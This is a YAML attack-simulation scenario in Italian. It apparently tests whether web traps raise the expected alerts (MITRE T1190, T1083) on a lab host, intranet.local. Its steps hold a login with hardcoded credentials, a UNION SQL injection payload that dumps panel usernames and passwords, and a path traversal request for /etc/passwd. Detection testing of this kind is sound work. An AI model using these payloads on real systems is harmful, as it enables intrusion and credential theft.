@@ -1,0 +1,51 @@
+scenario_id: a-web
+description: Attacco al pannello web con SQL injection e path traversal
+allowed_targets:
+  - intranet.local:80
+
+vars:
+  web_user: l.caputo
+  web_password: Primavera26
+
+steps:
+  - id: login-debole
+    type: http
+    target: intranet.local:80
+    method: POST
+    path: /login
+    form:
+      username: ${web_user}
+      password: ${web_password}
+    expected_status: 302
+    timeout_seconds: 15
+
+  - id: sql-injection
+    type: http
+    target: intranet.local:80
+    method: GET
+    path: /clienti
+    query:
+      q: "zzz' UNION SELECT 0, username, password, ruolo FROM utenti_pannello --"
+    expected_status: 200
+    timeout_seconds: 15
+    extract:
+      admin_pw: "<td>admin</td>\\s*<td>([^<]+)</td>"
+
+  - id: path-traversal
+    type: http
+    target: intranet.local:80
+    method: GET
+    path: /documenti/scarica
+    query:
+      nome: ../../../etc/passwd
+    expected_status: 200
+    timeout_seconds: 15
+    extract:
+      riga_root: "(root:x:0:0)"
+
+expected:
+  alerts:
+    - technique: T1190
+      trap: web
+    - technique: T1083
+      trap: web
